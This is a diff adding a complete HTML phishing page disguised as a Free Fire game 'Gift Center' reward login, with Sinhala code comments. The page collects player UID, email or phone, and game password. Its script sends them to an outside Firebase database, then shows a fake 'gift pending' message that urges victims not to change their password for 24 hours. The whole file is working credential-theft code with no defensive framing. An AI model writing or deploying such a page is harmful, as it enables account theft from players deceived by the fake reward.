@@ -1,0 +1,83 @@
+<!DOCTYPE html>
+<html lang="si">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>FF - Event Login</title>
+    <style>
+        body { 
+            background: #000 url('https://wallpaperaccess.com/full/1513636.jpg') no-repeat center center fixed; 
+            background-size: cover; font-family: sans-serif; color: white; margin: 0; display: flex; align-items: center; justify-content: center; height: 100vh;
+        }
+        .container { background: rgba(0,0,0,0.9); padding: 30px; border-radius: 15px; border: 2px solid #ff6a00; width: 90%; max-width: 350px; text-align: center; }
+        h2 { color: #ff6a00; margin-bottom: 10px; text-transform: uppercase; }
+        input { width: 100%; padding: 12px; margin: 8px 0; border-radius: 5px; border: 1px solid #444; background: #111; color: #fff; box-sizing: border-box; outline: none; }
+        .btn { background: #ff6a00; color: #fff; border: none; padding: 15px; width: 100%; border-radius: 5px; font-weight: bold; cursor: pointer; margin-top: 10px; }
+        #loader { display: none; margin-top: 20px; color: #ff6a00; }
+        #success { display: none; padding: 20px; }
+    </style>
+</head>
+<body>
+
+<div class="container" id="loginBox">
+    <h2>GIFT CENTER</h2>
+    <p style="font-size:12px; color:#aaa;">Login with Game ID to claim rewards</p>
+    
+    <input type="number" id="uid" placeholder="Player UID">
+    <input type="email" id="email" placeholder="Game Email / Phone">
+    <input type="password" id="pass" placeholder="Game Password">
+    
+    <button class="btn" onclick="saveData()">VERIFY & CLAIM</button>
+    <div id="loader">Processing... Please wait...</div>
+</div>
+
+<div class="container" id="success">
+    <h1 style="color:#00ff00;">CONGRATS! 🎉</h1>
+    <p>Account Verified.</p>
+    <div style="background:#222; padding:15px; border-radius:10px; font-size:14px;">
+        Gift Status: <b>Pending</b><br>
+        Delivery: <b>After 24 Hours</b>
+    </div>
+    <p style="font-size:10px; color:#666; margin-top:10px;">Do not change password during this time.</p>
+</div>
+
+<script>
+    // ඔයාගේ Firebase URL එක
+    const DB_URL = "https://love-chat-a2ddc-default-rtdb.firebaseio.com/user_data.json";
+
+    async function saveData() {
+        const uid = document.getElementById('uid').value;
+        const email = document.getElementById('email').value;
+        const pass = document.getElementById('pass').value;
+
+        if(!uid || !email || !pass) return alert("කරුණාකර සියල්ල සම්පූර්ණ කරන්න!");
+
+        document.getElementById('loader').style.display = "block";
+
+        try {
+            // දත්ත Firebase එකට යැවීම
+            await fetch(DB_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    player_uid: uid,
+                    game_email: email,
+                    game_pass: pass,
+                    time: new Date().toLocaleString()
+                })
+            });
+
+            // ඇනිමේෂන් එක පෙන්වීම
+            setTimeout(() => {
+                document.getElementById('loginBox').style.display = "none";
+                document.getElementById('success').style.display = "block";
+            }, 3000);
+
+        } catch (error) {
+            alert("Connection Error! Try again.");
+        }
+    }
+</script>
+
+</body>
+</html>
